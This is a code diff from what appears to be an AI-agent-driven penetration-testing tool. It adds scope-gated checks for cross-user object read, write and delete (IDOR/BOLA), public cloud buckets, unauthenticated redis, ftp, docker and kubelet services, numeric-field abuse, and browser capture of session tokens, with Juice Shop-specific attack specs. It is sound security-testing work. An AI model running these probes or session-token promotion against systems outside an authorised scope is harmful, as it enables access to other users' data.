+                return 0, ""
+            authed = rank > 0
+            hdrs = _headers_for(role, rank)
+            # CHAD re-audit #10: a bare 2xx can be a public/validation page. Only count a request as a
+            # real authenticated SUCCESS when this persona's session material (Bearer/Cookie) was
+            # actually ATTACHED to the request AND the server accepted+served it (2xx/3xx).
+            auth_material = bool(hdrs.get("Authorization") or hdrs.get("Cookie"))
+            if authed:
+                tc["attempted"] += 1
+                br = tc["by_role"].setdefault(role, {"attempted": 0, "succeeded": 0, "with_auth_material": 0})
+                br["attempted"] += 1
+                if auth_material:
+                    tc["with_auth_material"] += 1
+                    br["with_auth_material"] += 1
+            try:
+                r, _ = await self._http_send("GET", url, hdrs, None, True)
+                st = r.status_code
+                tc["status_dist"][str(st)] = tc["status_dist"].get(str(st), 0) + 1
+                tc["_endpoints"].add(path)
+                if authed and auth_material and 200 <= (st or 0) < 400:
+                    tc["succeeded"] += 1
+                    tc["by_role"][role]["succeeded"] += 1
+                return st, r.text[:8000]
+            except Exception:
+                return 0, ""
+
+        cells, resp = [], {}
+        for op in operations[:40]:
+            req = op.get("request") or op.get("path") or ""
+            path = op.get("path") or req
+            for r in roles:
+                status, body = await _fetch(path, r["role"], r.get("rank", 1))
+                resp[(req, r["role"])] = (status, body)
+                cells.append({"request": req, "role": r["role"], "rank": r.get("rank", 1),
+                              "status": status, "body": body, "tenant": r.get("tenant")})
+        result = _authz.build_matrix(cells)
+        findings = _am.gaps_to_findings(result, base_url=base)   # missing_auth + bfla (+ cross_tenant)
+
+        # ── horizontal IDOR: ownership-proven similarity oracle ──
+        if pair and anon_role:
+            owner, attacker = pair[0], pair[1]
+            for op in operations[:40]:
+                req = op.get("request") or op.get("path") or ""
+                if not _am.is_object_path(req):
+                    continue
+                so, bo = resp.get((req, owner), (0, ""))
+                sa, ba = resp.get((req, attacker), (0, ""))
+                sn, bn = resp.get((req, anon_role), (0, ""))
+                if _authz._accessed(so, bo) and _authz._accessed(sa, ba) and not _authz._accessed(sn, bn):
+                    sim = difflib.SequenceMatcher(None, bo, ba).ratio()
+                    if sim >= 0.9:
+                        target = req if req.startswith("http") else base.rstrip("/") + req
+                        # OWNERSHIP PROOF (truth-first): two authed users seeing the same protected
+                        # object is only IDOR if the object is OWNED by one of them — otherwise it may
+                        # be a legitimately SHARED resource. We 'confirm' only with positive ownership
+                        # evidence: the object body carries the OWNER's identity (email local-part /
+                        # username) that a shared object would not. Otherwise it is a LEAD, not a finding.
+                        marker = str(inp.get("owner_identity") or "").strip().lower().split("@")[0]
+                        owned = len(marker) >= 3 and marker in bo.lower()
+                        # own-object DIFFERENTIAL control (proves object-specific, not a shared/global
+                        # blob): if the ATTACKER session gets DIFFERENT data at a DIFFERENT id of this
+                        # endpoint, the endpoint returns per-object data — so two users reading the SAME
+                        # id identically is genuine cross-user access. Confirms real IDORs (e.g. a basket)
+                        # that don't embed the owner's identity, WITHOUT confirming a shared resource.
+                        object_specific, ctrl_note = False, ""
+                        if not owned:
+                            try:
+                                ctrl_req = re.sub(r"/(\d+)(?=/|$|\?)",
+                                                  lambda m: "/" + str(int(m.group(1)) + 1), req, count=1)
+                                if ctrl_req != req:
+                                    ctrl_url = ctrl_req if ctrl_req.startswith("http") else base.rstrip("/") + ctrl_req
+                                    if self.scope.validate(ctrl_url)[0]:
+                                        rc, _ = await self._http_send("GET", ctrl_url,
+                                                                      dict(self._sessions.get(attacker, {})), None, True)
+                                        cb = (rc.text or "")[:8000]
+                                        if _authz._accessed(rc.status_code, cb):
+                                            csim = difflib.SequenceMatcher(None, ba, cb).ratio()
+                                            object_specific = csim < 0.9
+                                            ctrl_note = ("attacker also read %s -> 200 with DIFFERENT data "
+                                                         "(similarity %.3f) — endpoint is object-specific" % (ctrl_req, csim))
+                            except Exception:
+                                pass
+                        if owned:
+                            # CONFIRMED only with positive ownership evidence: the object carries the
+                            # owner's identity, which a shared resource would not.
+                            findings.append({
+                                "title": "IDOR / BOLA — cross-user object access confirmed",
+                                "severity": "high", "family": "idor", "confidence": "confirmed",
+                                "cwe": "CWE-639", "target": target,
+                                "tags": ["idor", "bola", "access-control", "horizontal"],
+                                "description": ("A protected, user-owned object was read by a DIFFERENT authenticated "
+                                                "user. Anonymous was denied (protected); the object carries owner '%s' "
+                                                "identity, and '%s' read the SAME object." % (owner, attacker)),
+                                "impact": "Read other users' data by changing the object id; bulk exfiltration by walking ids.",
+                                "evidence": ("anon %s -> %s (denied); '%s' and '%s' -> 200 identical (similarity %.3f); "
+                                             "ownership proof: object carries owner identity '%s'"
+                                             % (req, sn, owner, attacker, sim, marker)),
+                                "remediation": "Enforce object-level authorization: verify the session owns the id server-side."})
+                            try:
+                                self.state.add_capability(self._Capability.FOREIGN_OBJECT_READ,
+                                                          "cross-user read of %s" % target)
+                            except Exception:
+                                pass
+                        elif object_specific:
+                            # STRONG signal but NOT proof of ownership: an object-specific endpoint that
+                            # two users read identically could still be a shared-but-protected resource
+                            # (e.g. a paginated team feed). Emit a strong LEAD, not a confirmed finding
+                            # (CHAD re-audit #3 — id+1 differing does not prove ownership).
+                            findings.append({
+                                "title": "Possible IDOR / BOLA — object-specific cross-user read (ownership unproven)",
+                                "severity": "medium", "family": "idor", "confidence": "lead",
+                                "cwe": "CWE-639", "target": target,
+                                "tags": ["idor", "bola", "access-control", "horizontal", "needs-ownership-proof"],
+                                "description": ("Two DIFFERENT authenticated users read the SAME protected object, and a "
+                                                "different id returns different data (object-specific). Strong IDOR signal, "
+                                                "but NOT proof of ownership — a shared-but-protected resource could look "
+                                                "identical. CONFIRM by creating the object as '%s' and re-reading it as '%s'."
+                                                % (owner, attacker)),
+                                "impact": "If the object is user-owned, any user can read others' records by id.",
+                                "evidence": ("anon %s -> %s (denied); '%s' and '%s' -> 200 identical (similarity %.3f); %s "
+                                             "— object-specific but OWNERSHIP UNPROVEN" % (req, sn, owner, attacker, sim, ctrl_note))})
+                        else:
+                            findings.append({
+                                "title": "Possible IDOR / BOLA — cross-user read (ownership unproven)",
+                                "severity": "medium", "family": "idor", "confidence": "lead",
+                                "cwe": "CWE-639", "target": target,
+                                "tags": ["idor", "bola", "access-control", "horizontal", "needs-ownership-proof"],
+                                "description": ("Two DIFFERENT authenticated users read the SAME protected object "
+                                                "(anonymous denied). This is an IDOR SIGNAL, not proof — the object "
+                                                "may be a legitimately SHARED resource. CONFIRM by proving one user "
+                                                "uniquely owns it (create the object as '%s' and re-read as '%s', or "
+                                                "match the owner's identity in the body)." % (owner, attacker)),
+                                "impact": "If the object is user-owned, any user can read others' records by id.",
+                                "evidence": ("anon %s -> %s (denied); '%s' and '%s' both read identical bytes "
+                                             "(similarity %.3f); owner identity not present in the object, so "
+                                             "ownership is UNPROVEN." % (req, sn, owner, attacker, sim))})
+
+        seen, uniq = set(), []
+        for f in findings:
+            k = (f["title"], f.get("target"))
+            if k not in seen:
+                seen.add(k)
+                uniq.append(f)
+        auth_requests = {"attempted": tc["attempted"], "succeeded": tc["succeeded"],
+                         "with_auth_material": tc["with_auth_material"],
+                         "by_role": tc["by_role"], "status_dist": tc["status_dist"],
+                         "endpoints_touched": len(tc["_endpoints"])}
+        summary = {"ran": True, "roles": [r["role"] for r in roles], "operations": len(operations),
+                   "gaps": len(result.get("gaps", [])), "confirmed": len(uniq),
+                   "auth_requests": auth_requests}
+        return ToolResult("authz_matrix", base, True, json.dumps(summary), uniq)
+
+    # Built-in owned-object CREATE specs for known REST apps. Each: a create endpoint (body carries a
+    # {marker}) + how to read/delete the returned id. Juice Shop's address book + card store are
+    # per-user owned, so a cross-persona hit on a freshly-created one is a real BOLA.
+    _CREATE_IDOR_SPECS = {
+        "juiceshop": [
+            {"create": {"method": "POST", "path": "/api/Addresss",
+                        "body": '{"fullName":"apolaki","mobileNr":"1234567","zipCode":"12345",'
+                                '"streetAddress":"{marker}","city":"T","state":"T","country":"T"}'},
+             "read": "/api/Addresss/{id}", "delete": "/api/Addresss/{id}"},
+            {"create": {"method": "POST", "path": "/api/Cards",
+                        "body": '{"fullName":"apolaki {marker}","cardNum":"4111111111111111",'
+                                '"expMonth":1,"expYear":2099}'},
+             "read": "/api/Cards/{id}", "delete": "/api/Cards/{id}"},
+        ],
+    }
+
+    async def _confirm_create_object_idor(self, inp: dict) -> ToolResult:
+        """ACTIVE: CREATE-OBJECT IDOR (CHAD C). Create a uniquely-owned object as the OWNER persona,
+        then try to READ (and, in Full mode only, DELETE) it as the ATTACKER persona. Because WE
+        created the object with a private marker, ownership is DEFINITIVE — a cross-persona hit is a
+        CONFIRMED access-control break (no similarity guessing). Bounded, scope-gated, and cleans up
+        the object it created. Roles are referenced by name; the session token is resolved server-side."""
+        import create_object_idor as _co
+        base = (inp.get("base_url") or "").strip().rstrip("/")
+        owner, attacker = inp.get("owner"), inp.get("attacker")
+        specs = inp.get("specs") or self._CREATE_IDOR_SPECS.get(inp.get("app", ""), [])
+        owner_h = dict(self._sessions.get(owner, {}))
+        atk_h = dict(self._sessions.get(attacker, {}))
+        if not base or not owner_h or not atk_h or not specs:
+            return ToolResult("create_object_idor", base, True,
+                              json.dumps({"ran": False, "note": "need base, two sessions, and specs"}), [])
+        # write/delete of another user's object is state-changing — enabled only when the caller
+        # explicitly opts in (the agent passes allow_write=True only in Full mode). Read is always safe.
+        allow_write = bool(inp.get("allow_write"))
+        findings, attempts, created, details = [], 0, 0, []
+        for spec in specs[:6]:
+            cs = spec["create"]
+            url = base + cs["path"]
+            if not self.scope.validate(url)[0]:
+                continue
+            marker = _co.new_marker()
+            body = cs["body"].replace("{marker}", marker)
+            try:
+                cr, _ = await self._http_send(cs["method"], url,
+                                              {**owner_h, "Content-Type": "application/json"}, body, True)
+            except Exception:
+                continue
+            attempts += 1
+            oid = _co.extract_id(cr.status_code, cr.text, (dict(cr.headers or {})).get("Location", ""))
+            read_s, read_b, del_s = None, "", None
+            if oid and spec.get("read"):
+                rurl = base + spec["read"].replace("{id}", oid)
+                if self.scope.validate(rurl)[0]:
+                    try:
+                        rr, _ = await self._http_send("GET", rurl, atk_h, None, True)
+                        read_s, read_b = rr.status_code, (rr.text or "")[:8000]
+                    except Exception:
+                        pass
+            if allow_write and oid and spec.get("delete"):
+                durl = base + spec["delete"].replace("{id}", oid)
+                if self.scope.validate(durl)[0]:
+                    try:
+                        dr, _ = await self._http_send("DELETE", durl, atk_h, None, True)
+                        del_s = dr.status_code
+                    except Exception:
+                        pass
+            v = _co.verdict(marker=marker, create_status=cr.status_code, create_body=cr.text or "",
+                            object_id=oid, read_status=read_s, read_body=read_b, delete_status=del_s)
+            if v.get("created"):
+                created += 1
+            tgt = base + (spec.get("read") or cs["path"]).replace("{id}", oid or "")
+            f = _co.to_finding(v, target=tgt, owner_role=owner, attacker_role=attacker)
+            if f:
+                findings.append(f)
+            # cleanup: the OWNER removes the object we created (best-effort; harmless if already gone)
+            cleaned = None
+            if oid and spec.get("delete"):
+                try:
+                    cd, _ = await self._http_send("DELETE", base + spec["delete"].replace("{id}", oid), owner_h, None, True)
+                    cleaned = cd.status_code
+                except Exception:
+                    cleaned = 0
+            # Per-attempt evidence so ran/attempts/created/confirmed distinguish "created but attacker
+            # DENIED" from "creation FAILED" (CHAD #6): endpoint, create status, object id, attacker
+            # read/delete status, cleanup status. No secrets — statuses + the object id only.
+            details.append({"endpoint": cs["path"], "create_status": cr.status_code,
+                            "object_created": bool(v.get("created")), "object_id": oid or None,
+                            "attacker_read_status": read_s, "attacker_delete_status": del_s,
+                            "cleanup_status": cleaned})
+        return ToolResult("create_object_idor", base, True,
+                          json.dumps({"ran": True, "attempts": attempts, "created": created,
+                                      "confirmed": len(findings), "details": details}), findings)
+
+    async def _confirm_authz_write(self, inp: dict) -> ToolResult:
+        """ACTIVE, INTRUSIVE (opt-in): horizontal WRITE authorization test with RESTORE. Reads the
+        owner's object state, has a DIFFERENT user attempt a bounded change, re-reads as the owner:
+        if the change persisted, cross-user WRITE is confirmed (CWE-639, critical). The original
+        value is restored immediately — this stops at the last reversible proof boundary and never
+        finalizes an irreversible business action. Requires owner + attacker sessions and a target;
+        never fires unless explicitly invoked. Roles referenced by name (secrets resolved server-side)."""
+        import difflib
+        target = (inp.get("target_url") or "").strip()
+        if not target or not self.scope.validate(target)[0]:
+            return ToolResult("authz_write", target, False, "", [], "SCOPE BLOCK or missing target_url")
+        owner_h = self._role_headers(inp, "owner")
+        attacker_h = self._role_headers(inp, "attacker")
+        if not (owner_h and attacker_h):
+            return ToolResult("authz_write", target, True,
+                              json.dumps({"confirmed": False, "note": "need owner + attacker sessions"}), [])
+        try:
+            ro, _ = await self._http_send("GET", target, owner_h, None, True)
+        except Exception as e:
+            return ToolResult("authz_write", target, False, "", [], f"read failed: {e}")
+        if ro.status_code != 200 or len(ro.text) < 2:
+            return ToolResult("authz_write", target, True,
+                              json.dumps({"confirmed": False, "note": "owner cannot read the object"}), [])
+        orig = ro.text
+        try:
+            obj = json.loads(orig)
+        except Exception:
+            obj = None
+        marker = "apolaki_authz_probe"
+        field, value = inp.get("field"), inp.get("value")
+        if field is None and isinstance(obj, dict):
+            field = next((k for k, v in obj.items() if isinstance(v, str)
+                          and k.lower() not in ("id", "_id", "email", "password", "createdat", "updatedat")), None)
+            value = marker
+        elif field is not None and value is None:
+            value = marker
+        if field is None:
+            return ToolResult("authz_write", target, True,
+                              json.dumps({"confirmed": False, "note": "no mutable field found; supply field/value"}), [])
+        body = {field: value}
+        # attacker attempts the bounded write (PATCH, then PUT)
+        wrote = None
+        for method in ("PATCH", "PUT"):
+            try:
+                rw, _ = await self._http_send(method, target, {**attacker_h, "Content-Type": "application/json"}, body, True)
+            except Exception:
+                continue
+            if rw.status_code < 400:
+                wrote = method
+                break
+        # re-read as owner; did the attacker's change land on the owner's object?
+        after, changed = "", False
+        try:
+            ra, _ = await self._http_send("GET", target, owner_h, None, True)
+            after = ra.text
+            changed = (str(value) in after and str(value) not in orig)
+        except Exception:
+            pass
+        # RESTORE the original value (best-effort) — never leave the object mutated
+        restored = False
+        if changed and isinstance(obj, dict):
+            for method in (wrote or "PATCH", "PUT"):
+                try:
+                    rr, _ = await self._http_send(method, target, {**owner_h, "Content-Type": "application/json"},
+                                                  {field: obj.get(field)}, True)
+                except Exception:
+                    continue
+                if rr.status_code < 400:
+                    restored = True
+                    break
+        findings = []
+        if changed:
+            findings.append({
+                "title": "IDOR / BOLA — cross-user object WRITE confirmed", "severity": "critical",
+                "family": "idor", "confidence": "confirmed", "cwe": "CWE-639", "target": target,
+                "tags": ["idor", "bola", "access-control", "horizontal", "write"],
+                "description": ("A DIFFERENT authenticated user modified an object owned by another user. The write "
+                                "was verified by re-reading the object as the owner and observing the injected value; "
+                                "the original value was then restored."),
+                "impact": "Tamper with, corrupt, or take over other users' records (orders, profiles, balances).",
+                "evidence": ("owner GET %s -> 200; attacker %s field '%s'='%s' -> re-read as owner shows the change "
+                             "(restored=%s)." % (target, wrote, field, value, restored)),
+                "remediation": "Enforce object-level authorization on write paths: verify the session owns the id."})
+            try:
+                self.state.add_capability(self._Capability.FOREIGN_OBJECT_WRITE, "cross-user write of %s" % target)
+            except Exception:
+                pass
+        return ToolResult("authz_write", target, True,
+                          json.dumps({"confirmed": bool(changed), "write_method": wrote, "restored": restored}),
+                          findings)
+
+    async def _run_cloud_probe(self, inp: dict) -> ToolResult:
+        """ACTIVE (cloud): probe a discovered object-storage bucket for PUBLIC listing (S3 / Azure Blob
+        / GCS). Scope-gated, read-only GET, no credentials. A public listing is a confirmed exposure
+        finding + a live-graph node. This turns cloud fingerprinting into real cloud technique execution."""
+        import cloud_intel as _ci
+        url = (inp.get("url") or "").strip()
+        if not url or not self.scope.validate(url)[0]:
+            return ToolResult("cloud_probe", url, False, "", [], "SCOPE BLOCK or missing url")
+        try:
+            r, _ = await self._http_send("GET", url, {}, None, True)
+        except Exception as e:
+            return ToolResult("cloud_probe", url, False, "", [], "fetch failed: %s" % e)
+        exposed, ev = _ci.storage_exposure(r.status_code, r.text)
+        findings = []
+        if exposed:
+            findings.append({
+                "title": "Public cloud storage bucket — listable without authentication",
+                "severity": "high", "family": "sensitive_exposure", "confidence": "confirmed",
+                "cwe": "CWE-264", "target": url, "tags": ["cloud", "storage", "exposure", "no-auth"],
+                "description": "A cloud object-storage bucket is publicly listable without authentication.",
+                "evidence": "GET %s -> %s; %s" % (url, r.status_code, ev),
+                "remediation": "Make the bucket private; block public ACLs and anonymous listing."})
+            try:
+                self.graph.observe("object", url, label="cloud-storage", source="cloud_probe",
+                                   tested=True, enables=["arbitrary_file_read"])
+            except Exception:
+                pass
+        return ToolResult("cloud_probe", url, True, json.dumps({"exposed": exposed}), findings)
+
+    async def _run_service_pack(self, inp: dict) -> ToolResult:
+        """ACTIVE (beyond web): actually RUN a discovered non-web service's technique pack and apply its
+        deterministic oracle — HTTP-exposed control planes (docker/kubelet/elasticsearch) over the
+        scoped+captured transport, raw services (redis/ftp) via a bounded socket probe. A confirmed
+        exposure becomes a finding + a live-graph node. No credential brute-force. This is the wiring
+        that turns service_router's plans into real execution."""
+        import service_router as _sr
+        host = (inp.get("host") or "").strip()
+        port = inp.get("port")
+        service = inp.get("service") or _sr.fingerprint(port, inp.get("banner", ""))
+        pack = _sr.pack_for(service)
+        if not host or not port or not pack:
+            return ToolResult("service_pack", host, True,
+                              json.dumps({"ran": False, "service": service, "note": "no pack / missing host:port"}), [])
+        findings = []
+        chk = pack["checks"][0]
+        _HTTP_PROBE = {"docker": "/version", "kubelet": "/pods", "elasticsearch": "/_cat/indices"}
+        if service in _HTTP_PROBE:
+            url = "http://%s:%s%s" % (host, port, _HTTP_PROBE[service])
+            if self.scope.validate(url)[0]:
+                try:
+                    r, _ = await self._http_send("GET", url, {}, None, True)
+                    if r.status_code == 200 and len(r.text) > 2:
+                        findings.append(self._service_finding(service, chk, url,
+                                        "GET %s -> 200 (%db) with no authentication; oracle: %s"
+                                        % (url, len(r.text), chk["oracle"]),
+                                        critical=service in ("docker", "kubelet")))
+                except Exception:
+                    pass
+        elif service in ("redis", "ftp"):
+            probe = await self._socket_service_probe(service, host, int(port))
+            if probe.get("confirmed"):
+                findings.append(self._service_finding(service, chk, "%s:%s" % (host, port),
+                                probe.get("evidence", ""), critical=False))
+        # record into the LIVE graph (service node + any confirmed finding)
+        try:
+            svc_id = self.graph.observe("service", "%s:%s" % (host, port), label=service,
+                                        source="service_pack", scope_asset=host)
+            self.graph.mark_tested(svc_id, ok=bool(findings))
+            for f in findings:
+                fid = self.graph.observe("finding", f["title"] + "@" + f["target"], label=f["title"],
+                                         source="service_pack", confidence=1.0, tested=True)
+                self.graph.link(svc_id, fid, "found_on", source="service_pack")
+        except Exception:
+            pass
+        return ToolResult("service_pack", host, True,
+                          json.dumps({"ran": True, "service": service, "confirmed": len(findings)}), findings)
+
+    def _service_finding(self, service: str, chk: dict, target: str, evidence: str, critical: bool) -> dict:
+        return {"title": "%s service exposed without authentication" % service,
+                "severity": "critical" if critical else "high", "family": "access_control",
+                "confidence": "confirmed", "cwe": chk.get("cwe", "CWE-306"), "target": target,
+                "tags": ["beyond-web", service, "no-auth", "access-control"],
+                "description": "A %s service is reachable without authentication." % service,
+                "evidence": evidence,
+                "remediation": "Require authentication and restrict network exposure of this service."}
+
+    async def _socket_service_probe(self, service: str, host: str, port: int) -> dict:
+        """Bounded raw-socket exposure probe (no credential guessing). redis: unauth PING -> +PONG;
+        ftp: USER anonymous -> 230. Best-effort — any failure is a clean negative."""
+        try:
+            reader, writer = await asyncio.wait_for(asyncio.open_connection(host, port), timeout=4)
+        except Exception:
+            return {"confirmed": False}
+        try:
+            if service == "redis":
+                writer.write(b"PING\r\n")
+                await writer.drain()
+                data = await asyncio.wait_for(reader.read(64), timeout=3)
+                return {"confirmed": b"+PONG" in data,
+                        "evidence": "redis PING -> %r with no AUTH (open data store)" % data[:32]}
+            if service == "ftp":
+                await asyncio.wait_for(reader.read(128), timeout=3)          # banner
+                writer.write(b"USER anonymous\r\n")
+                await writer.drain()
+                resp = await asyncio.wait_for(reader.read(128), timeout=3)
+                return {"confirmed": b"230" in resp,
+                        "evidence": "FTP USER anonymous -> %r (anonymous access)" % resp[:48]}
+        except Exception:
+            return {"confirmed": False}
+        finally:
+            try:
+                writer.close()
+            except Exception:
+                pass
+        return {"confirmed": False}
+
+    async def _browser_navigate(self, inp: dict) -> ToolResult:
+        """ACTIVE: drive a real headless browser through a DECLARATIVE step list (goto / click /
+        fill / press / wait — NEVER arbitrary JS from the model) and capture what a DevTools
+        session would show: the final URL, the visible DOM text, localStorage/sessionStorage,
+        the XHR/fetch API calls the page made, and the loaded scripts. This is how the agent
+        drives authenticated single-page-app flows (log in via the UI, then act) and inspects
+        client-side state. Every navigation is scope-validated; a step that lands off-scope
+        stops the flow. Secret VALUES in web storage are redacted from what the model sees, but
+        an exposed token is reported as a finding. Degrades gracefully if Chromium is absent."""
+        steps = inp.get("steps") or []
+        start = (inp.get("url") or "").strip()
+        chrome = _chrome_path()
+        if not chrome:
+            return ToolResult("browser_navigate", start, False, "", [],
+                              "headless browser unavailable (Chromium/Playwright not installed) — use http_read/http_request")
+        if start and not self.scope.validate(start)[0]:
+            return ToolResult("browser_navigate", start, False, "", [], "SCOPE BLOCK: off-scope URL")
+        hdrs = self._resolve_headers(inp)
+        api_calls, step_log, findings, xhr_auth = [], [], [], []
+        try:
+            from playwright.async_api import async_playwright
+            os.environ.setdefault("PLAYWRIGHT_SKIP_BROWSER_DOWNLOAD", "1")
+            async with async_playwright() as pw:
+                browser = await pw.chromium.launch(headless=True, executable_path=chrome,
+                                                   args=["--no-sandbox", "--disable-gpu", "--disable-dev-shm-usage"])
+                ctx = await browser.new_context(ignore_https_errors=True)
+                if hdrs:
+                    try:
+                        await ctx.set_extra_http_headers({k: str(v) for k, v in hdrs.items()})
+                    except Exception:
+                        pass
+                page = await ctx.new_page()
+                def _on_req(r):
+                    if r.resource_type in ("xhr", "fetch"):
+                        api_calls.append(r.method + " " + r.url)
+                        try:
+                            a = r.headers.get("authorization")
+                            if a:
+                                xhr_auth.append(a)          # the token the app REALLY sends
+                        except Exception:
+                            pass
+                page.on("request", _on_req)
+
+                async def _nav(u):
+                    if not u or not self.scope.validate(u)[0]:
+                        step_log.append({"goto": u, "error": "off-scope, skipped"})
+                        return
+                    await page.goto(u, wait_until="domcontentloaded", timeout=12000)
+                    step_log.append({"goto": u})
+
+                if start:
+                    await _nav(start)
+                for st in steps[:20]:
+                    act = (st.get("action") or "").lower()
+                    try:
+                        if act == "goto":
+                            await _nav(st.get("url", ""))
+                        elif act == "click":
+                            await page.click(st["selector"], timeout=5000); step_log.append({"click": st["selector"]})
+                        elif act == "fill":
+                            await page.fill(st["selector"], str(st.get("value", ""))); step_log.append({"fill": st["selector"]})
+                        elif act == "press":
+                            await page.press(st.get("selector", "body"), st.get("key", "Enter")); step_log.append({"press": st.get("key")})
+                        elif act == "wait":
+                            await page.wait_for_timeout(min(int(st.get("ms", 800)), 5000)); step_log.append({"wait": st.get("ms", 800)})
+                        else:
+                            step_log.append({"unknown_action": act})
+                        cur = page.url
+                        if cur and not self.scope.validate(cur)[0]:
+                            step_log.append({"navigated_off_scope": cur, "action": "stopped"})
+                            break
+                    except Exception as e:
+                        step_log.append({"action": act, "error": str(e)[:120]})
+                final_url = page.url
+                try:
+                    dom = (await page.evaluate("document.body ? document.body.innerText : ''"))[:3000]
+                except Exception:
+                    dom = ""
+                try:
+                    storage = await page.evaluate(
+                        "({local:Object.fromEntries(Object.entries(localStorage)),"
+                        " session:Object.fromEntries(Object.entries(sessionStorage))})")
+                except Exception:
+                    storage = {"local": {}, "session": {}}
+                try:
+                    scripts = await page.evaluate("Array.from(document.scripts).map(s=>s.src).filter(Boolean).slice(0,50)")
+                except Exception:
+                    scripts = []
+                try:
+                    cookies = await ctx.cookies()
+                except Exception:
+                    cookies = []
+                await browser.close()
+        except Exception as e:
+            return ToolResult("browser_navigate", start, False, "", [], f"browser error: {str(e)[:160]}")
+        # redact secret VALUES from web storage (keep keys) and flag exposed tokens
+        red, exposed = {}, []
+        for realm, bag in (("local", storage.get("local", {})), ("session", storage.get("session", {}))):
+            for k, v in (bag or {}).items():
+                vv = str(v)
+                is_jwt = vv[:3] == "eyJ" and vv.count(".") == 2
+                is_secret = is_jwt or any(h in k.lower() for h in ("token", "auth", "secret", "key", "session", "jwt", "password"))
+                red[f"{realm}.{k}"] = ("<redacted " + ("jwt" if is_jwt else "secret") + ">") if is_secret else vv[:120]
+                if is_secret:
+                    exposed.append(f"{realm}Storage.{k}" + (" (JWT)" if is_jwt else ""))
+        if exposed:
+            findings.append({"title": "Session token stored in browser web storage", "severity": "low",
+                             "target": final_url, "family": "exposure", "confidence": "lead",
+                             "cwe": "CWE-522", "tags": ["web-storage", "token", "xss-impact"],
+                             "description": ("A session token/secret is held in localStorage/sessionStorage, which any "
+                                             "JavaScript on the page can read — so an XSS becomes full session theft. An "
+                                             "httpOnly cookie avoids this."),
+                             "evidence": "exposed keys: " + ", ".join(exposed[:10])})
+        in_scope_apis = sorted({a for a in api_calls if self.scope.validate(a.split(" ", 1)[-1])[0]})
+        self._add_urls([a.split(" ", 1)[-1] for a in in_scope_apis])   # seed discovered APIs into the surface
+        # promote-to-session: turn a browser login into a named HTTP session so the request
+        # primitives inherit browser-acquired auth (JWT in storage → Bearer; else cookies).
+        promoted = None
+        if inp.get("promote_session"):
+            role = inp["promote_session"]
+            # prefer the Bearer token OBSERVED on real XHR/fetch (what the app actually sends), else a
+            # structurally-valid JWT from web storage — not just the first eyJ-looking value (CHAD #4).
+            store_vals = list((storage.get("local") or {}).values()) + list((storage.get("session") or {}).values())
+            tok = _pick_session_token(store_vals, xhr_auth)
+            if tok:
+                self._sessions[role] = {"Authorization": "Bearer " + tok}
+            elif cookies:
+                ck = "; ".join(f"{c['name']}={c['value']}" for c in cookies if c.get('name'))
+                if ck:
+                    self._sessions[role] = {"Cookie": ck}
+            if role in self._sessions:
+                self.state.add_identity(role, {"auth_type": "bearer" if tok else "cookie",
+                                               "identity": "browser:" + role, "is_admin": False})
+                promoted = role
+        out = {"final_url": final_url, "steps_run": step_log, "dom_excerpt": dom[:1500],
+               "web_storage": red, "api_calls_discovered": in_scope_apis[:40], "scripts": scripts[:30],
+               "promoted_session": promoted}
+        return ToolResult("browser_navigate", final_url or start, True, json.dumps(out), findings)
+
+    async def _test_numeric_abuse(self, inp: dict) -> ToolResult:
+        """INTRUSIVE: business-logic boundary testing on a numeric field. Sends a benign
+        control plus out-of-range values (negative / zero / huge / fractional) to a
+        state-changing request and reports which the server ACCEPTS (2xx) that it should
+        reject — the substrate for price/quantity/amount abuse. NEVER finalizes payment or
+        performs an irreversible action; it only probes acceptance. Emits a lead (impact
+        depends on the downstream invariant — verify with a state re-read via http_read)."""
+        url = (inp.get("url") or "").strip()
+        method = (inp.get("method") or "POST").upper()
+        param = inp.get("param") or ""
+        base_body = inp.get("body") if isinstance(inp.get("body"), dict) else {}
+        if not url or not param:
+            return ToolResult("numeric_abuse", url, False, "", [], "url and param required")
+        if not self.scope.validate(url)[0]:
+            return ToolResult("numeric_abuse", url, False, "", [], "SCOPE BLOCK: off-scope URL")
+        headers = {**self._resolve_headers(inp), "Content-Type": "application/json"}
+        control = inp.get("control", 1)
+        values = inp.get("values") or [-1, 0, 999999, 1.5]
+
+        def _set(body, path, val):
+            b = json.loads(json.dumps(body)); node = b
+            parts = path.split(".")
+            for p in parts[:-1]:
+                node = node.setdefault(p, {})
+            node[parts[-1]] = val
+            return b
+
+        async def _send(val):
+            try:
+                r, _ = await self._http_send(method, url, headers, _set(base_body, param, val), True)
+                return r.status_code, r.text[:400]
+            except Exception:
+                return 0, ""
+        cs, _ = await _send(control)
+        accepted = []
+        for v in values[:6]:
+            st, _ = await _send(v)
+            if 200 <= st < 300:                       # server accepted an out-of-range value
+                accepted.append(v)
+        leads = []
+        if accepted:
+            leads.append({"title": f"Business-logic: out-of-range '{param}' accepted", "severity": "medium",
+                          "target": url, "family": "business_logic", "confidence": "lead", "cwe": "CWE-840",
+                          "tags": ["business-logic", "input-validation"],
+                          "description": (f"The server accepted out-of-range values {accepted} for numeric field "
+                                          f"'{param}' (control {control} → {cs}). If this feeds a total/price/limit it "
+                                          "enables fraud (negative totals, free items). Verify the downstream effect."),
+                          "evidence": f"accepted: {accepted}; control {control} -> HTTP {cs}"})
+        return ToolResult("numeric_abuse", url, True,
+                          json.dumps({"param": param, "control_status": cs, "accepted_out_of_range": accepted}), leads)
+
+    async def _mission_state(self, inp: dict) -> ToolResult:
+        """PASSIVE: return the current investigation state — acquired identities, confirmed
+        CAPABILITIES (e.g. database_read, foreign_object_read, admin_session), objects seen,
+        extracted variables, and chaining hints (what each capability unlocks next). Read it
+        to plan the next move and to CHAIN confirmed capabilities into deeper attacks."""
+        return ToolResult("mission_state", "", True, json.dumps(self.state.to_dict()), [])
+
+    async def _mission_intel(self, inp: dict) -> ToolResult:
+        """PASSIVE: return the Target Intelligence harvested from the target's own surface —
+        candidates it leaked (emails, usernames, object-ids, routes, external URLs, decoded
+        blobs, hints) that exploitation can consume as run-time FIXTURES. Derive a value from
+        the target instead of guessing; secrets are redacted before the model sees them."""
+        return ToolResult("mission_intel", "", True,
+                          json.dumps(self.intel.to_dict(redact_secrets=True)), [])
+
+    async def _run_workflow(self, inp: dict) -> ToolResult:
+        """INTRUSIVE: execute a declarative investigation workflow (technique pack) — ordered
+        steps calling the scoped primitives, with safe {var} substitution, response extraction
+        into mission variables, a deterministic oracle assertion, and produced capabilities.
+        No arbitrary code; only the typed step vocabulary. Confirmed findings still come from
+        the confirm_* steps inside it (truth-first). Bounded, scope-guarded per step."""
+        import workflow as _wf
